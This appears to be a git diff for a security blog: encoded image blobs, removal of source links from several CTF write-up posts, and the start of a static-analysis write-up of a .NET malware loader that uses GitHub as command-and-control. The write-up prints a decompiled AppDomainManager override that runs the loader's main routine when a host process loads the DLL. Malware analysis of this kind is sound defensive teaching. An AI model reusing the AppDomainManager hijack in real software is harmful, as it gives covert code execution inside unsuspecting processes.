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
+
+literal 0
+HcmV?d00001
+
+diff --git a/public/assets/images/posts/yaoguai-ctf-2025-qualifications/img3.jpg b/public/assets/images/posts/yaoguai-ctf-2025-qualifications/img3.jpg
+new file mode 100644
+index 0000000000000000000000000000000000000000..111676d53526e6a30cc732a13640ac4627dc3b16
+GIT binary patch
+literal 6328
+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
+
+literal 0
+HcmV?d00001
+
+diff --git a/src/content/posts/67-iq-reverse-engineering-writeup.md b/src/content/posts/67-iq-reverse-engineering-writeup.md
+index 40dac75..2c1b6bc 100644
+--- a/src/content/posts/67-iq-reverse-engineering-writeup.md
++++ b/src/content/posts/67-iq-reverse-engineering-writeup.md
+@@ -8,7 +8,6 @@ category: "CTF Write-ups"
+ draft: false
+ lang: "en"
+ comment: false
+-sourceLink: "https://medium.com/@yousseefmohamed18/quick-brain-warm-up-reverse-engineering-writeup-f9ab630bb721"
+ ---
+ ![](/assets/images/posts/67-iq-reverse-engineering-writeup/img1.jpeg)
+ 
+diff --git a/src/content/posts/67-iq-unintended-solution.md b/src/content/posts/67-iq-unintended-solution.md
+index a8b11b2..373062a 100644
+--- a/src/content/posts/67-iq-unintended-solution.md
++++ b/src/content/posts/67-iq-unintended-solution.md
+@@ -8,7 +8,6 @@ category: "CTF Write-ups"
+ draft: false
+ lang: "en"
+ comment: false
+-sourceLink: "https://medium.com/@yousseefmohamed18/quick-brain-warm-up-unintended-solution-d145f3a42d84"
+ ---
+ ### Challenge Overview
+ 
+diff --git a/src/content/posts/contrail-osint-writeup.md b/src/content/posts/contrail-osint-writeup.md
+index 187e291..e5b1c0b 100644
+--- a/src/content/posts/contrail-osint-writeup.md
++++ b/src/content/posts/contrail-osint-writeup.md
+@@ -8,7 +8,6 @@ category: "CTF Write-ups"
+ draft: false
+ lang: "en"
+ comment: false
+-sourceLink: "https://medium.com/@yousseefmohamed18/contrail-osint-a5b898ba9d02"
+ ---
+ ### Challenge Description
+ 
+diff --git a/src/content/posts/peakyblinders-malware-writeup.md b/src/content/posts/peakyblinders-malware-writeup.md
+index 55110f0..77dfb2c 100644
+--- a/src/content/posts/peakyblinders-malware-writeup.md
++++ b/src/content/posts/peakyblinders-malware-writeup.md
+@@ -9,6 +9,365 @@ draft: false
+ lang: "en"
+ comment: false
+ ---
+-Static analysis of a .NET loader from the PeakyBlinders MalOps challenge.
++*A beginner-friendly, static-only walkthrough of a .NET loader that treats GitHub as its command-and-control channel.*
+ 
+-[Read the full write-up on Notion](https://app.notion.com/p/PeakyBlinders-1285e1a5e46d8390942301885cff3524)
++**Category:** Loader · **Difficulty:** Easy · **Tools:** Detect It Easy (DIE), de4dot, dnSpy, Python
++
++One note before we start: everything below is static analysis. I never executed the sample, and I’d gently suggest you never run unknown files on your daily machine either. Static analysis gets you surprisingly far with .NET samples — everything is sitting right there in the binary, you just have to make it readable again.
++
++### The sample
++
++The challenge hands you one file called `challenge`. No extension, no instructions, thirty questions to answer. Here’s what the file says for itself:
++
++- File: challenge
++- Type: PE32 .NET DLL (MSIL/C#), CLR v4.0.30319
++- Size: 33,308 bytes
++- SHA-256: 64cdbac35641e956372f315088d9d6d89cebe9916894ef24c359b699fba29f24
++
++A loader, in malware terms, is a small program whose entire job is to prepare the ground and bring in a bigger second-stage payload. This one reports the machine it lands on to its operator, picks up instructions, and decrypts and runs an extra .NET module from disk. The twist that makes it fun: all of that communication goes through GitHub, a service nobody blocks, because half the internet depends on it.
++
++Our goal is to make the code readable enough to see all of this clearly, and to pick up the answers to the challenge questions along the way.
++
++### First look: Detect It Easy
++
++I like starting with DIE because it settles two questions early: what exactly is this file, and is it going to fight back while I work on it?
++
++For this sample the answers were “.NET DLL” and “yes, a little”:
++
++![](/assets/images/posts/peakyblinders-malware-writeup/img1.png)
++
++*Detect It Easy: PE32 .NET DLL, MSIL/C#, protected with Obfuscar 1.0*
++
++DIE reads it as PE32, MSIL/C#, built against .NET Framework 4.5.2 on CLR v4.0.30319 — and flags one line in red: **Protector: Obfuscar(1.0)**. That answers the “how is it obfuscated” question in one word: Obfuscar.
++
++Obfuscar is an open-source obfuscator for .NET. It renames every class and method into meaningless junk and reshuffles code so nothing reads naturally. Compared to commercial protectors it’s mild, and de4dot makes short work of it:
++
++```text
++de4dot.exe challenge
++```
++
++The cleaned file opens in dnSpy with readable (if not exactly meaningful) names, and four classes give us our first map of the sample:
++
++- RuntimeBroker.Init — the entry class; something here runs as soon as a .NET host loads the DLL
++- ns0.Class0 — the main logic: persistence, GitHub traffic, second-stage loading
++- ns0.Class2 — sandbox and analysis-tool checks
++- ns0.Class4 — builds a fingerprint of the machine
++
++None of those names means anything yet, but the layout already tells a story: a startup hook, a big worker class, an anti-analysis class and a fingerprint helper. That’s the anatomy of a loader. Let’s walk through it in order.
++
++### Step 1: How does a DLL with no Main even start?
++
++The sample is a DLL, so there’s no `Main` method and nothing calls it the usual way. Instead it declares a class called `RuntimeBroker.Init` that inherits from `AppDomainManager` — and that’s the whole trick.
++
++In .NET, an application domain is the workspace the CLR sets up for a running program. A host can register a custom `AppDomainManager` type, and the CLR will construct it automatically when the domain is created. Malware loves this: if some innocent .NET process loads the DLL, the malicious code runs before the host’s own logic does.
++
++Here’s the override, straight from dnSpy:
++
++```csharp
++public override void InitializeNewDomain(AppDomainSetup appDomainInfo)
++{
++    Environment.CurrentDirectory = AppDomain.CurrentDomain.BaseDirectory;
++
++    if (!AppDomain.CurrentDomain.IsDefaultAppDomain())
++        return;
++
++    Class0.smethod_0();   // the actual main routine
++}
++```
++
